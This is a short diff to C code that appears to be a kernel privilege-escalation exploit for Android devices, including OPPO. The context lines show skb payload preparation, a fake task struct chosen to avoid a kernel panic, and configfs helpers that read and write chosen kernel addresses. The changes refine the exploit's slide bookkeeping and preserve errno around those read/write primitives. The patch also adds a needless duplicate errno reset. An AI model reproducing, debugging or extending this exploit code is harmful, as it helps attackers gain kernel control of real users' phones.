@@ -879,6 +879,8 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
               (write_left == SLIDE_BOOTID_DATA) ? "bootid_data" : "sysctl_bootid",
               (unsigned long long)write_left);
     }
+    slide_topo_parent = write_pc;
+    slide_topo_left = write_left;
     write_right = 0;
     /* fake_task not init_task — avoids init_task PI wake panic on OPPO. */
     waiter_task = fake_task;
@@ -1515,9 +1517,12 @@ ssize_t configfs_write_once(int fd, uintptr_t target, const void *data, size_t l
   }
 
   errno = 0;
+  errno = 0;
   ssize_t wr = pwrite(fd, data, len, 0);
+  int wr_errno = errno; /* preserve pwrite errno across alarm/sigaction */
   cfg_alarm_restore(&sa_old, cfg_rem);
   pthread_mutex_unlock(&g_cfg_alarm_mtx);
+  errno = wr_errno;
   return wr;
 }
 
@@ -1547,10 +1552,13 @@ ssize_t configfs_read_once(int fd, uintptr_t target, void *data, size_t len) {
   }
 
   errno = 0;
+  errno = 0;
   ssize_t rd = pread(fd, data, len, pos);
-  pr_info("cfg rd: pread ret=%zd errno=%d\n", rd, rd < 0 ? errno : 0);
+  int rd_errno = errno; /* preserve pread errno (e.g. EINTR) across logging/restore */
+  pr_info("cfg rd: pread ret=%zd errno=%d\n", rd, rd < 0 ? rd_errno : 0);
   cfg_alarm_restore(&sa_old, cfg_rem);
   pthread_mutex_unlock(&g_cfg_alarm_mtx);
+  errno = rd_errno;
   return rd;
 }
 
